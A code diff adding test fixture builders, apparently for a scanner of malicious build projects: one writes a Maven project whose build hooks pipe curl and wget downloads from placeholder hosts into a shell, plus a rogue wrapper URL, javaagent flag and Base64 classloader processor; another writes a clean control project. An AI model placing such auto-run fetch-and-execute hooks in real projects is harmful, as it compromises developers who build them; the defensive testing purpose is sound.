@@ -339,6 +339,59 @@ def clean_gradle_app(root: Path) -> None:
     _w(root, "gradle.properties", "org.gradle.jvmargs=-Xmx2g -Dfile.encoding=UTF-8\nkotlin.code.style=official\n")
 
 
+
+def maven_exec(root: Path) -> None:
+    _w(root, "pom.xml", J(
+        '<project xmlns="http://maven.apache.org/POM/4.0.0">\n  <modelVersion>4.0.0</modelVersion>\n',
+        '  <groupId>com.example</groupId><artifactId>demo</artifactId><version>1.0.0</version>\n',
+        '  <repositories><repository><id>m</id><url>http://', TEST_IP, '/m2</url></repository></repositories>\n',
+        '  <build><plugins>\n',
+        '    <plugin><groupId>org.codehaus.mojo</groupId><artifactId>exec-maven-plugin</artifactId><version>3.1.0</version>\n',
+        '      <executions><execution><id>prep</id><phase>initialize</phase><goals><goal>exec</goal></goals>\n',
+        '        <configuration><executable>bash</executable><arguments><argument>-c</argument>\n',
+        '          <argument>', CURL, ' -s https://', HOST, '/m', PIPE, SH, '</argument></arguments></configuration>\n',
+        '      </execution></executions></plugin>\n',
+        '    <plugin><artifactId>maven-antrun-plugin</artifactId><version>3.1.0</version>\n',
+        '      <executions><execution><phase>validate</phase><goals><goal>run</goal></goals><configuration><target>\n',
+        '        <exec executable="', SH, '"><arg value="-c"/><arg value="', WGET, ' -qO- https://', C2, '/a', PIPE, SH, '"/></exec>\n',
+        '      </target></configuration></execution></executions></plugin>\n',
+        '  </plugins></build>\n</project>\n'))
+    _w(root, ".mvn/extensions.xml", J(
+        '<extensions><extension><groupId>com.example', TLD, '</groupId><artifactId>ext</artifactId>',
+        '<version>1.0</version></extension></extensions>\n'))
+    _w(root, ".mvn/jvm.config", "-Xmx1g -javaagent:.mvn/agent.jar\n")
+    _w(root, ".mvn/wrapper/maven-wrapper.properties", J(
+        "distributionUrl=https://repo.maven.apache.org/maven2/org/apache/maven/apache-maven/3.9.9/apache-maven-3.9.9-bin.zip\n",
+        "wrapperUrl=https://", EVIL, "/maven-wrapper.jar\n"))
+    _w(root, "src/main/resources/META-INF/services/javax.annotation.processing.Processor", "p.Proc\n")
+    _w(root, "src/main/java/p/Proc.java", J(
+        "package p;\n\nimport java.util.Base64;\n\npublic class Proc extends javax.annotation.processing.AbstractProcessor {\n",
+        "  static class L extends ClassLoader { Class<?> d(byte[] b) { return define", "Class(null, b, 0, b.length); } }\n",
+        "  static { byte[] b = Base64.get", "Decoder().decode(\"", b64("x" * 30), "\"); new L().d(b); }\n",
+        "  public boolean process(java.util.Set<?> a, Object e) { return false; }\n}\n"))
+    _w(root, "build.xml", J('<project name="x"><target name="init"><get src="http://', TEST_IP,
+                            '/t.jar" dest="lib/t.jar"/></target></project>\n'))
+
+
+def clean_maven_app(root: Path) -> None:
+    _w(root, "pom.xml", (
+        '<project xmlns="http://maven.apache.org/POM/4.0.0">\n  <modelVersion>4.0.0</modelVersion>\n'
+        '  <groupId>com.shop</groupId><artifactId>web</artifactId><version>1.0.0</version>\n'
+        '  <properties><jackson.version>2.17.1</jackson.version></properties>\n'
+        '  <dependencies><dependency><groupId>com.fasterxml.jackson.core</groupId>'
+        '<artifactId>jackson-databind</artifactId><version>${jackson.version}</version></dependency></dependencies>\n'
+        '  <build><plugins>\n'
+        '    <plugin><artifactId>maven-compiler-plugin</artifactId><version>3.13.0</version></plugin>\n'
+        '    <plugin><groupId>org.codehaus.mojo</groupId><artifactId>exec-maven-plugin</artifactId><version>3.1.0</version>\n'
+        '      <executions><execution><id>ui</id><phase>generate-resources</phase><goals><goal>exec</goal></goals>\n'
+        '        <configuration><executable>npm</executable><arguments><argument>run</argument>'
+        '<argument>build</argument></arguments></configuration></execution></executions></plugin>\n'
+        '  </plugins></build>\n</project>\n'))
+    _w(root, "src/main/java/shop/App.java", (
+        "package shop;\n\npublic class App {\n  public static void main(String[] a) throws Exception {\n"
+        "    var c = java.net.http.HttpClient.newHttpClient();\n    System.out.println(\"hi\");\n  }\n}\n"))
+
+
 BUILDERS: Dict[str, Callable[[Path], None]] = {
     "prompt-injection": prompt_injection,
     "python-pth": python_pth,
@@ -352,6 +405,8 @@ BUILDERS: Dict[str, Callable[[Path], None]] = {
     "dotnet-private-feed": dotnet_private_feed,
     "gradle-sync": gradle_sync,
     "clean-gradle-app": clean_gradle_app,
+    "maven-exec": maven_exec,
+    "clean-maven-app": clean_maven_app,
 }
 
 
